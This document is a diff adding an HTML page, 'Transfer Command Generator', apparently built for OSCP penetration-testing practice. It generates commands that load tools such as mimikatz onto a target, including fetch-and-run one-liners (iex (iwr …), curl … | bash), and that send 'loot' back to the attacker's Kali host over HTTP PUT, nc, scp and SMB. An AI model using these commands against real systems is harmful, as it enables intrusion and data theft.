@@ -1,0 +1,390 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="robots" content="noindex">
+<title>Transfer Command Generator</title>
+<style>
+  :root {
+    --bg: #0d1117; --panel: #161b22; --panel2: #1c2230; --line: #2a3242;
+    --text: #d6dde6; --dim: #8b96a5; --green: #3ddc84; --green-dim: #1f6f45;
+    --amber: #f0b429; --blue: #58a6ff;
+    --mono: ui-monospace, "JetBrains Mono", "Cascadia Code", Consolas, "Courier New", monospace;
+  }
+  * { box-sizing: border-box; }
+  html, body { margin: 0; height: 100%; }
+  body { background: var(--bg); color: var(--text); font-family: system-ui, -apple-system, "Segoe UI", "Hiragino Sans", "Noto Sans JP", sans-serif; font-size: 14px; }
+  .app { display: grid; grid-template-columns: 250px 1fr; height: 100vh; }
+
+  aside { background: var(--panel); border-right: 1px solid var(--line); display: flex; flex-direction: column; min-height: 0; }
+  aside h1 { font-family: var(--mono); font-size: 14px; color: var(--green); margin: 0; padding: 14px 14px 10px; letter-spacing: .5px; }
+  .search { margin: 0 10px 8px; }
+  .list { overflow-y: auto; flex: 1; padding-bottom: 8px; }
+  .group { font-size: 11px; color: var(--dim); text-transform: uppercase; letter-spacing: 1px; padding: 10px 14px 4px; }
+  .item { display: flex; align-items: center; gap: 6px; padding: 6px 14px; cursor: pointer; font-family: var(--mono); font-size: 12.5px; border-left: 3px solid transparent; }
+  .item:hover { background: var(--panel2); }
+  .item.active { background: #12261b; border-left-color: var(--green); color: var(--green); }
+  .item .name { flex: 1; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+  .item .del { color: var(--dim); visibility: hidden; border: 0; background: none; cursor: pointer; font-size: 14px; padding: 0 2px; }
+  .item:hover .del { visibility: visible; }
+  .item .del:hover { color: #ff7b72; }
+  .add { border-top: 1px solid var(--line); padding: 10px; display: grid; gap: 6px; }
+  .add .row { display: flex; gap: 6px; }
+  .add .row input { flex: 1; min-width: 0; }
+  .add small { color: var(--dim); font-size: 11px; line-height: 1.4; }
+
+  main { overflow-y: auto; padding: 18px 22px 40px; min-width: 0; }
+  main h2 { font-family: var(--mono); color: var(--green); font-size: 18px; margin: 0 0 14px; }
+  .fields { display: grid; grid-template-columns: repeat(auto-fit, minmax(190px, 1fr)); gap: 10px 14px; background: var(--panel); border: 1px solid var(--line); border-radius: 6px; padding: 12px 14px; }
+  .fields label { display: block; font-size: 11px; color: var(--dim); margin-bottom: 4px; letter-spacing: .3px; }
+  input, select { width: 100%; background: var(--bg); color: var(--text); border: 1px solid var(--line); border-radius: 4px; padding: 7px 9px; font-family: var(--mono); font-size: 13px; outline: none; }
+  input:focus, select:focus { border-color: var(--green-dim); }
+  input::placeholder { color: #4d5866; }
+  .fields .sep { grid-column: 1 / -1; font-size: 11px; color: var(--blue); letter-spacing: .5px; border-top: 1px solid var(--line); padding-top: 8px; margin-top: 2px; }
+  .fields .sep:first-child { border-top: 0; padding-top: 0; margin-top: 0; }
+
+  .tabs { display: flex; gap: 4px; margin: 16px 0 6px; border-bottom: 1px solid var(--line); flex-wrap: wrap; }
+  .tab { background: none; border: 0; color: var(--dim); padding: 8px 14px; cursor: pointer; font-size: 13px; border-bottom: 2px solid transparent; margin-bottom: -1px; }
+  .tab:hover { color: var(--text); }
+  .tab.active { color: var(--green); border-bottom-color: var(--green); }
+  .tabnote { color: var(--dim); font-size: 12px; margin: 6px 0 4px; }
+
+  .method { font-family: var(--mono); font-size: 13px; color: var(--blue); margin: 18px 0 8px; letter-spacing: .5px; }
+  .card { background: var(--panel); border: 1px solid var(--line); border-radius: 6px; margin-bottom: 10px; }
+  .card-head { display: flex; align-items: center; gap: 10px; padding: 8px 12px; border-bottom: 1px solid var(--line); }
+  .card-head .title { font-weight: 600; font-size: 13px; flex: 1; }
+  .card-head .tag { font-family: var(--mono); font-size: 10.5px; color: var(--amber); border: 1px solid #5a4510; border-radius: 3px; padding: 1px 5px; }
+  .copy { background: var(--panel2); color: var(--text); border: 1px solid var(--line); border-radius: 4px; padding: 3px 10px; font-size: 12px; cursor: pointer; }
+  .copy:hover { border-color: var(--green-dim); }
+  .copy.done { color: var(--green); border-color: var(--green-dim); }
+  pre { margin: 10px 12px; padding: 10px 12px; font-family: var(--mono); font-size: 12.5px; white-space: pre-wrap; word-break: break-all; border-left: 3px solid var(--green); background: var(--bg); border-radius: 0 4px 4px 0; cursor: pointer; }
+  pre .ph { color: var(--amber); }
+  .note { color: var(--dim); font-size: 12px; padding: 0 12px 10px; line-height: 1.5; }
+  .hint { color: var(--dim); font-size: 12px; margin-top: 6px; }
+
+  @media (max-width: 760px) {
+    .app { grid-template-columns: 1fr; height: auto; }
+    aside { max-height: 45vh; }
+  }
+</style>
+</head>
+<body>
+<div class="app">
+  <aside>
+    <h1>OSCP Tools</h1>
+    <div class="search"><input id="q" placeholder="絞り込み"></div>
+    <div class="list" id="list"></div>
+    <div class="add">
+      <div class="row">
+        <input id="newPath" placeholder="potato/nc.exe">
+        <select id="newOs" style="width:78px"><option value="win">Win</option><option value="linux">Linux</option></select>
+      </div>
+      <button class="copy" id="addBtn">一覧に足す</button>
+      <small>Serve Dir からの相対パス。足した分はこのブラウザに保存されます。</small>
+    </div>
+  </aside>
+
+  <main>
+    <h2>Transfer Command Generator</h2>
+
+    <div class="fields">
+      <div class="sep">Kali</div>
+      <div><label>LHOST（Kali の IP）</label><input id="lhost" placeholder="tun0 の IP"></div>
+      <div><label>LPORT（HTTP サーバー）</label><input id="lport" placeholder="8000"></div>
+      <div><label>Serve Dir（配るフォルダ）</label><input id="serve" placeholder="/opt/tools"></div>
+      <div><label>Loot Dir（受け取るフォルダ）</label><input id="loot" placeholder="~/loot"></div>
+      <div><label>Kali User（scp 用）</label><input id="kuser" placeholder="Kali のユーザー名"></div>
+      <div><label>SMB Share 名</label><input id="share" placeholder="share"></div>
+      <div><label>SMB User:Pass（空なら認証なし）</label><input id="smbcred" placeholder="user:pass"></div>
+
+      <div class="sep">ダウンロード（Kali → 標的）</div>
+      <div><label>File Path（Serve Dir からのパス）</label><input id="fpath" placeholder="mimikatz.exe"></div>
+      <div><label>Save As（標的での名前）</label><input id="fname" placeholder="自動"></div>
+      <div><label>Windows の保存先（空なら今いる場所）</label><input id="wdir" placeholder="C:\Windows\Temp"></div>
+      <div><label>Linux の保存先（空なら今いる場所）</label><input id="ldir" placeholder="/tmp"></div>
+
+      <div class="sep">アップロード（標的 → Kali）</div>
+      <div><label>Windows で送るファイル</label><input id="upwin" placeholder="C:\Users\Public\loot.zip"></div>
+      <div><label>Linux で送るファイル</label><input id="uplin" placeholder="/tmp/loot.tar.gz"></div>
+    </div>
+    <div class="hint">入力はこのブラウザ（localStorage）にだけ保存されます。どこにも送信しません。コマンドの枠をクリックしてもコピーできます。</div>
+
+    <div class="tabs" id="tabs"></div>
+    <div class="tabnote" id="tabnote"></div>
+    <div id="out"></div>
+  </main>
+</div>
+
+<script>
+// 既定の一覧（/opt/tools の中身）。左下から足せる
+const DEFAULT_TOOLS = [
+  ["win", "Rubeus.exe"], ["win", "mimikatz.exe"], ["win", "winPEASx64.exe"], ["win", "Seatbelt.exe"],
+  ["win", "SharpHound.ps1"], ["win", "PowerUp.ps1"], ["win", "PowerView.ps1"], ["win", "PrivescCheck.ps1"],
+  ["win", "BadSuccessor.ps1"], ["win", "RunasCs.exe"], ["win", "chisel.exe"], ["win", "ligolo-ng/agent.exe"],
+  ["win", "potato/nc.exe"], ["win", "potato/GodPotato-NET4.exe"], ["win", "potato/PrintSpoofer64.exe"],
+  ["win", "potato/SigmaPotato.exe"], ["win", "potato/JuicyPotato.exe"], ["win", "potato/DeadPotato-NET4.exe"],
+  ["linux", "linpeas.sh"], ["linux", "pspy64"], ["linux", "ligolo-ng/agent"],
+];
+
+const KEY = "transfer-gen-v2";
+const FIELDS = ["lhost", "lport", "serve", "loot", "kuser", "share", "smbcred", "fpath", "fname", "wdir", "ldir", "upwin", "uplin"];
+const state = Object.assign({
+  lhost: "", lport: "8000", serve: "/opt/tools", loot: "~/loot", kuser: "", share: "share", smbcred: "",
+  fpath: "mimikatz.exe", fname: "", wdir: "", ldir: "", upwin: "", uplin: "",
+  tab: "wdown", custom: [], hidden: [],
+}, JSON.parse(localStorage.getItem(KEY) || "{}"));
+const save = () => localStorage.setItem(KEY, JSON.stringify(state));
+
+const $ = (id) => document.getElementById(id);
+const esc = (s) => String(s).replace(/[&<>"]/g, (c) => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;" }[c]));
+const ph = (name) => "\u0000" + name + "\u0001";   // 空欄の目印（表示で <NAME> に色を付ける）
+const base = (p) => p.split(/[\\/]/).pop();
+
+function tools() {
+  const seen = new Set();
+  return DEFAULT_TOOLS.concat(state.custom).filter(([os, p]) => {
+    const k = os + "|" + p;
+    if (seen.has(k) || state.hidden.includes(k)) return false;
+    seen.add(k); return true;
+  });
+}
+
+function vals() {
+  const t = (k) => state[k].trim();
+  const fpath = t("fpath") || ph("FILE");
+  const name = t("fname") || base(fpath);
+  const cred = state.smbcred.includes(":") ? state.smbcred.split(/:(.*)/s) : ["", ""];
+  const wdir = t("wdir").replace(/[\\/]+$/, "");
+  const ldir = t("ldir").replace(/\/+$/, "");
+  const upwin = t("upwin") || ph("WIN_FILE");
+  const uplin = t("uplin") || ph("LINUX_FILE");
+  return {
+    L: t("lhost") || ph("LHOST"), P: t("lport") || "8000",
+    serve: (t("serve") || "/opt/tools").replace(/\/+$/, ""), loot: (t("loot") || "~/loot").replace(/\/+$/, ""),
+    ku: t("kuser") || ph("KALI_USER"), share: t("share") || "share", su: cred[0].trim(), sp: cred[1],
+    path: fpath, winpath: fpath.replace(/\//g, "\\"), name,
+    wout: wdir ? `${wdir}\\${name}` : name, wfull: wdir ? `${wdir}\\${name}` : null,
+    lout: ldir ? `${ldir}/${name}` : name,
+    upwin, upwinName: base(upwin.replace(/[\u0000\u0001]/g, "")) || "file", uplin, uplinName: base(uplin.replace(/[\u0000\u0001]/g, "")) || "file",
+  };
+}
+
+// 方向ごと・方法ごとのコマンド
+function build(x) {
+  const url = `http://${x.L}:${x.P}/${x.path}`;
+  const isPs1 = /\.ps1$/i.test(x.name), isExe = /\.exe$/i.test(x.name);
+  const unc = `\\\\${x.L}\\${x.share}\\${x.winpath}`;
+  const putW = `http://${x.L}:${x.P}/${x.upwinName}`, putL = `http://${x.L}:${x.P}/${x.uplinName}`;
+  const needPut = "Kali 側は「HTTP サーバー（ダウンロードとアップロード）」を起動しておく。Loot Dir に保存される。";
+  const needSsh = `Kali 側で ssh を起動しておく（Kali 側タブ）。パスワードは Kali のユーザー ${x.ku} のもの。`;
+  const T = {};
+
+  T.wdown = { note: "標的の Windows で打つ。Kali 側は「HTTP サーバー」を起動しておく（Kali 側タブ）。", groups: [
+    ["iwr", [
+      { t: "Invoke-WebRequest", tag: "PowerShell", cmd: `Invoke-WebRequest -Uri "${url}" -OutFile "${x.wout}" -UseBasicParsing` },
+      { t: "iwr（短い形）", tag: "PowerShell", cmd: `iwr -uri ${url} -OutFile ${x.wout}` },
+      { t: "cmd から PowerShell を呼ぶ", tag: "cmd", cmd: `powershell -c "iwr -uri ${url} -OutFile ${x.wout}"` },
+      ...(isPs1 ? [
+        { t: "ps1 をディスクに置かずに読み込む", tag: "PowerShell", cmd: `iex (iwr -UseBasicParsing ${url})`,
+          n: "読み込んだ後は、そのスクリプトの関数（Invoke-AllChecks など）を同じ PowerShell で打つ。" },
+        { t: "ps1 を読み込む（WebClient 版）", tag: "PowerShell", cmd: `IEX (New-Object Net.WebClient).DownloadString('${url}')` },
+      ] : []),
+    ]],
+    ["curl", [
+      { t: "curl.exe", tag: "cmd / PowerShell", cmd: `curl.exe ${url} -o ${x.wout}`,
+        n: "Windows 10 1803 以降に入っている。PowerShell 5.1 の curl は iwr の別名なので、.exe まで打つ。" },
+    ]],
+    ["wget", [
+      { t: "wget（PowerShell の別名）", tag: "PowerShell", cmd: `wget ${url} -OutFile ${x.wout}`,
+        n: "Windows に wget は無い。PowerShell 5.1 では wget が iwr の別名なので、この形で動く。cmd と PowerShell 7 では使えない。" },
+    ]],
+    ["scp", [
+      { t: "scp で Kali から取ってくる", tag: "cmd / PowerShell", cmd: `scp ${x.ku}@${x.L}:${x.serve}/${x.path} ${x.wout}`,
+        n: `Windows 10 1809 以降の OpenSSH クライアント。${needSsh}` },
+    ]],
+    ["その他", [
+      { t: "certutil", tag: "cmd", cmd: `certutil -urlcache -split -f ${url} ${x.wout}`, n: "Defender に止められることがある。その時は iwr か curl.exe を使う。" },
+      { t: "bitsadmin", tag: "cmd", cmd: `bitsadmin /transfer job /download /priority normal ${url} ${x.wfull || "%cd%\\" + x.name}`,
+        n: "保存先は完全なパスが要る。PowerShell の中で打つ時は %cd% を $pwd に替える。" },
+      { t: "WebClient DownloadFile", tag: "PowerShell", cmd: `(New-Object Net.WebClient).DownloadFile('${url}', "${x.wfull || "$pwd\\" + x.name}")`,
+        n: "保存先は完全なパスで渡す（相対パスだと別の場所に保存される）。" },
+      { t: "SMB から copy", tag: "SMB", cmd: `copy ${unc} ${x.wout}`, n: "Kali 側は「SMB サーバー」を起動しておく。" },
+      ...(x.su ? [{ t: "SMB に資格情報付きで繋いでから copy", tag: "SMB", cmd: `net use \\\\${x.L}\\${x.share} /user:${x.su} ${x.sp} && copy ${unc} ${x.wout}` }] : []),
+      ...(isExe ? [{ t: "SMB 上の exe を置かずに実行", tag: "SMB", cmd: unc, n: "引数はこの後ろに続けて書く。" }] : []),
+    ]],
+  ]};
+
+  T.wup = { note: "標的の Windows で打つ。送るファイルは上の「Windows で送るファイル」。", groups: [
+    ["iwr", [
+      { t: "Invoke-WebRequest で PUT", tag: "PowerShell", cmd: `Invoke-WebRequest -Uri ${putW} -Method Put -InFile "${x.upwin}" -UseBasicParsing`, n: needPut },
+    ]],
+    ["curl", [
+      { t: "curl.exe で PUT", tag: "cmd / PowerShell", cmd: `curl.exe -T "${x.upwin}" ${putW}`, n: needPut },
+    ]],
+    ["wget", [
+      { t: "wget（PowerShell の別名）で PUT", tag: "PowerShell", cmd: `wget -Uri ${putW} -Method Put -InFile "${x.upwin}" -UseBasicParsing`,
+        n: "PowerShell 5.1 の wget は iwr の別名。" + needPut },
+    ]],
+    ["scp", [
+      { t: "scp で Kali へ送る", tag: "cmd / PowerShell", cmd: `scp "${x.upwin}" ${x.ku}@${x.L}:${x.loot}/`, n: needSsh },
+    ]],
+    ["その他", [
+      { t: "SMB に copy", tag: "SMB", cmd: `copy "${x.upwin}" \\\\${x.L}\\${x.share}\\`, n: "Kali 側は「SMB サーバー」。Serve Dir に保存される。" },
+      { t: "base64 にして画面から写す", tag: "PowerShell", cmd: `[Convert]::ToBase64String([IO.File]::ReadAllBytes("${x.upwin}"))`,
+        n: "通信がどれも駄目な時。出た文字列を Kali 側の「base64 から戻す」に貼る。小さいファイル向け。" },
+    ]],
+  ]};
+
+  T.ldown = { note: "標的の Linux で打つ。Kali 側は「HTTP サーバー」を起動しておく（Kali 側タブ）。", groups: [
+    ["curl", [
+      { t: "curl", cmd: `curl ${url} -o ${x.lout}` },
+      { t: "ディスクに置かずに実行（シェルスクリプト）", tag: "sh", cmd: `curl -s ${url} | bash`, n: "linpeas.sh などのシェルスクリプト向け。" },
+    ]],
+    ["wget", [
+      { t: "wget", cmd: `wget ${url} -O ${x.lout}` },
+    ]],
+    ["scp", [
+      { t: "scp で Kali から取ってくる", cmd: `scp ${x.ku}@${x.L}:${x.serve}/${x.path} ${x.lout}`, n: needSsh },
+    ]],
+    ["iwr", [
+      { t: "PowerShell（pwsh）が入っている時", tag: "pwsh", cmd: `pwsh -c "iwr -uri ${url} -OutFile ${x.lout}"`, n: "普通の Linux には無い。無ければ curl / wget を使う。" },
+    ]],
+    ["その他", [
+      { t: "実行権を付ける", cmd: `chmod +x ${x.lout}` },
+      { t: "nc で受け取る", tag: "nc", cmd: `nc ${x.L} ${x.P} > ${x.lout}`, n: "Kali 側は「nc で 1 ファイルを渡す」を先に起動する。終わったら Ctrl+C。" },
+      { t: "curl も wget も無い時（bash の /dev/tcp）", tag: "bash", cmd: `bash -c 'exec 3<>/dev/tcp/${x.L}/${x.P}; echo -e "GET /${x.path} HTTP/1.0\\r\\n\\r\\n" >&3; cat <&3 | sed "1,/^\\r$/d" > ${x.lout}'`,
+        n: "バイナリでも壊れずに受け取れる（GNU sed の時）。" },
+    ]],
+  ]};
+
+  T.lup = { note: "標的の Linux で打つ。送るファイルは上の「Linux で送るファイル」。", groups: [
+    ["curl", [
+      { t: "curl で PUT", cmd: `curl -T ${x.uplin} ${putL}`, n: needPut },
+    ]],
+    ["wget", [
+      { t: "wget で PUT", cmd: `wget --method=PUT --body-file=${x.uplin} ${putL} -O-`, n: "BusyBox の wget は --method が無いので使えない。" + needPut },
+    ]],
+    ["scp", [
+      { t: "scp で Kali へ送る", cmd: `scp ${x.uplin} ${x.ku}@${x.L}:${x.loot}/`, n: needSsh },
+    ]],
+    ["iwr", [
+      { t: "PowerShell（pwsh）が入っている時", tag: "pwsh", cmd: `pwsh -c "iwr -Uri ${putL} -Method Put -InFile ${x.uplin}"`, n: needPut },
+    ]],
+    ["その他", [
+      { t: "nc で送る", tag: "nc", cmd: `nc -w 3 ${x.L} ${x.P} < ${x.uplin}`, n: `Kali 側で先に nc -lvnp ${x.P} > ${x.uplinName} を起動しておく。` },
+      { t: "base64 にして画面から写す", cmd: `base64 -w0 ${x.uplin}`, n: "通信がどれも駄目な時。出た文字列を Kali 側の「base64 から戻す」に貼る。" },
+    ]],
+  ]};
+
+  const putServer = `mkdir -p ${x.loot} && cd ${x.serve} && python3 -c 'import http.server as h,os;f=lambda s:(open(os.path.join(os.path.expanduser("${x.loot}"),os.path.basename(s.path)),"wb").write(s.rfile.read(int(s.headers["Content-Length"]))),s.send_response(201),s.end_headers());h.HTTPServer(("",${x.P}),type("H",(h.SimpleHTTPRequestHandler,),{"do_PUT":f,"do_POST":f})).serve_forever()'`;
+  T.kali = { note: "Kali で打つ。標的に打たせる前に起動しておく。", groups: [
+    ["HTTP", [
+      { t: "HTTP サーバー（ダウンロードだけ）", cmd: `cd ${x.serve} && python3 -m http.server ${x.P}`,
+        n: "標的から届いたリクエストがこの画面に出る。200 なら渡せている、404 ならパスが違う。" },
+      { t: "HTTP サーバー（ダウンロードとアップロード）", cmd: putServer,
+        n: "Serve Dir のファイルを GET で配り、PUT で届いたファイルを Loot Dir に保存する。iwr / curl / wget のアップロードはこれで受ける。" },
+    ]],
+    ["scp", [
+      { t: "ssh を起動する", cmd: `sudo systemctl start ssh` },
+      { t: "終わったら止める", cmd: `sudo systemctl stop ssh` },
+      { t: "Kali から標的へ送る（標的の ssh に入れる時）", cmd: `scp ${x.serve}/${x.path} ${ph("USER")}@${ph("VICTIM_IP")}:${x.lout.includes("/") ? x.lout : "/tmp/" + x.name}` },
+      { t: "標的から Kali へ取ってくる（標的の ssh に入れる時）", cmd: `scp ${ph("USER")}@${ph("VICTIM_IP")}:${x.uplin} ${x.loot}/` },
+    ]],
+    ["SMB", [
+      { t: "SMB サーバー（impacket）", cmd: `impacket-smbserver ${x.share} ${x.serve} -smb2support${x.su ? ` -username ${x.su} -password ${x.sp}` : ""}`,
+        n: "新しい Windows は認証なしの SMB を拒むことがある。その時は SMB User:Pass を入れる。" },
+    ]],
+    ["その他", [
+      { t: "nc で 1 ファイルを渡す", tag: "nc", cmd: `nc -lvnp ${x.P} < ${x.serve}/${x.path}` },
+      { t: "nc で 1 ファイルを受け取る", tag: "nc", cmd: `nc -lvnp ${x.P} > ${x.loot}/${x.uplinName}` },
+      { t: "base64 から戻す", cmd: `echo '${ph("BASE64")}' | base64 -d > ${x.loot}/${x.upwinName}`, n: "標的で出した base64 の文字列を貼る。" },
+      { t: "届いたファイルが壊れていないか見る", cmd: `md5sum ${x.loot}/*`, n: "標的側は Windows なら certutil -hashfile <ファイル> MD5、Linux なら md5sum で比べる。" },
+    ]],
+  ]};
+  return T;
+}
+
+const TABS = [["wdown", "Windows ダウンロード"], ["wup", "Windows アップロード"], ["ldown", "Linux ダウンロード"], ["lup", "Linux アップロード"], ["kali", "Kali 側"]];
+
+function renderList() {
+  const q = $("q").value.trim().toLowerCase();
+  let html = "";
+  for (const [os, label] of [["win", "Windows"], ["linux", "Linux"]]) {
+    const items = tools().filter(([o, p]) => o === os && p.toLowerCase().includes(q));
+    if (!items.length) continue;
+    html += `<div class="group">${label}</div>`;
+    for (const [o, p] of items) {
+      html += `<div class="item${p === state.fpath ? " active" : ""}" data-p="${esc(p)}" data-os="${o}"><span class="name" title="${esc(p)}">${esc(base(p))}</span>` +
+        `<button class="del" data-k="${esc(o + "|" + p)}" title="一覧から外す">×</button></div>`;
+    }
+  }
+  $("list").innerHTML = html || `<div class="group">該当なし</div>`;
+}
+
+const hl = (cmd) => esc(cmd).replace(/\u0000(\w+)\u0001/g, '<span class="ph">&lt;$1&gt;</span>');
+
+function renderOut() {
+  const tab = build(vals())[state.tab];
+  $("tabs").innerHTML = TABS.map(([k, l]) => `<button class="tab${state.tab === k ? " active" : ""}" data-tab="${k}">${l}</button>`).join("");
+  $("tabnote").textContent = tab.note;
+  $("out").innerHTML = tab.groups.map(([m, cards]) => `<div class="method">${esc(m)}</div>` + cards.map((e) =>
+    `<div class="card"><div class="card-head"><span class="title">${esc(e.t)}</span>` +
+    (e.tag ? `<span class="tag">${esc(e.tag)}</span>` : "") +
+    `<button class="copy">Copy</button></div><pre>${hl(e.cmd)}</pre>` +
+    (e.n ? `<div class="note">${esc(e.n)}</div>` : "") + `</div>`).join("")).join("");
+}
+
+function render() { renderList(); renderOut(); }
+
+for (const id of FIELDS) {
+  $(id).value = state[id];
+  $(id).addEventListener("input", (e) => { state[id] = e.target.value; save(); render(); });
+}
+$("q").addEventListener("input", renderList);
+
+$("list").addEventListener("click", (e) => {
+  const del = e.target.closest(".del");
+  if (del) { state.hidden.push(del.dataset.k); save(); render(); return; }
+  const it = e.target.closest(".item");
+  if (!it) return;
+  state.fpath = it.dataset.p; state.fname = "";
+  state.tab = it.dataset.os === "linux" ? "ldown" : "wdown";
+  $("fpath").value = state.fpath; $("fname").value = "";
+  save(); render();
+});
+
+$("addBtn").addEventListener("click", () => {
+  const p = $("newPath").value.trim().replace(/^\/+/, "");
+  if (!p) return;
+  const os = $("newOs").value;
+  state.custom.push([os, p]);
+  state.hidden = state.hidden.filter((k) => k !== os + "|" + p);
+  state.fpath = p; state.fname = ""; state.tab = os === "linux" ? "ldown" : "wdown";
+  $("fpath").value = p; $("fname").value = ""; $("newPath").value = "";
+  save(); render();
+});
+$("newPath").addEventListener("keydown", (e) => { if (e.key === "Enter") $("addBtn").click(); });
+
+$("tabs").addEventListener("click", (e) => {
+  const t = e.target.closest(".tab"); if (!t) return;
+  state.tab = t.dataset.tab; save(); renderOut();
+});
+
+async function copyText(text, btn) {
+  try { await navigator.clipboard.writeText(text); }
+  catch {
+    const ta = document.createElement("textarea"); ta.value = text; document.body.appendChild(ta);
+    ta.select(); document.execCommand("copy"); ta.remove();
+  }
+  if (btn) { btn.textContent = "Copied"; btn.classList.add("done"); setTimeout(() => { btn.textContent = "Copy"; btn.classList.remove("done"); }, 1200); }
+}
+$("out").addEventListener("click", (e) => {
+  const card = e.target.closest(".card"); if (!card) return;
+  if (e.target.closest(".copy") || e.target.closest("pre")) copyText(card.querySelector("pre").textContent, card.querySelector(".copy"));
+});
+
+render();
+</script>
+</body>
+</html>
